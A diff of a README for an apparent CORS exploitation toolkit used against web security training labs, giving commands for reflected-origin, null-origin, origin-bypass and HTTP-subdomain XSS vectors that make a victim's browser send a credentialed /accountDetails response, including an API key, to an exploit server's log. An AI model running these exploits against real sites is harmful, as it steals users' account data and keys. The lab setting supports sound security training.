@@ -1,29 +1,35 @@
 # CORS
 
+Log in, probe the credentialed endpoint with a spoofed `Origin:` (`--session` is your own cookie), and branch on ACAO:
+
 ```
-python -m lib.cors.driver <lab-url> <exploit-url> --vector <name>
+python -m lib.cors.probe <lab-url> --session <session-cookie> --path /accountDetails --origin https://example.com   # or --origin null
 ```
-Publishes an exploit that makes the victim's browser read a credentialed endpoint
-(`--target-path`, default `/accountDetails`) cross-origin and post the response to the
-exploit server (`--sink`, default the exploit server's `/log`). Delivers on run; then read
-the exploit server **Access log** and submit the captured `apikey`. `--no-deliver` only stores.
 
-## Pick `--vector` — resend `/accountDetails` in Burp Repeater with a spoofed `Origin:`
+- arbitrary origin reflected → (1) reflect
+- only `null` reflected      → (2) null
+- neither reflected          → (3) bypass
 
-| Observation                                                   | Vector    | solve.py / flags |
-|---------------------------------------------------------------|-----------|------------------|
-| any `Origin:` reflected in `Access-Control-Allow-Origin`      | `reflect` | `reflected-origin` (`--sink /log`, relative) |
-| only `Origin: null` reflected                                 | `null`    | `null-origin` (sandboxed iframe → null origin) |
-| `http://` subdomain reflected; subdomain has an XSS sink      | —         | `insecure-subdomain` (bespoke `--payload`) |
+## (1) reflect
 
-`--vector reflect` serves a bare `<script>`; `--vector null` wraps it in a
-`sandbox="allow-scripts allow-top-navigation allow-forms"` iframe `srcdoc`.
+```
+python -m lib.cors.reflect <lab-url> <exploit-url> --path /accountDetails --sink /log   # --no-deliver to store only
+```
 
-## Insecure protocols (subdomain XSS)
+## (2) null
 
-Not a generic vector — the `stock` subdomain sends `X-Frame-Options: SAMEORIGIN` and Chrome
-upgrades its `http://` page, so the exploit lives in the lab's `solve.py`: it injects the
-exfil XHR into the stock checker's `productId` XSS, opens it with `window.open`, then after a
-delay navigates the popup to `/exploit?race` which runs `history.back()` to make Chrome load
-the page over HTTP. Adjust the `window.open`/delay/`history.back()` race there if it stalls.
-`--payload '<html>'` ships any fully custom body.
+```
+python -m lib.cors.null <lab-url> <exploit-url> --path /accountDetails --sink /log   # --no-deliver to store only
+```
+
+## (3) bypass — sweep the origin-validation cheat sheet
+
+```
+python -m lib.cors.bypass <lab-url> --session <session-cookie> --path /accountDetails --trusted <whitelisted-host> --attacker <exploit-host> --list origins
+```
+
+## special — http subdomain in the allowlist (subdomain XSS)
+
+```
+python -m lib.cors.subdomain <lab-url> <exploit-url> --path /accountDetails --sink /log --template 'http://stock.{host}/?productId=4<script>{js}%3c/script>&storeId=1'   # --no-deliver to store only
+```
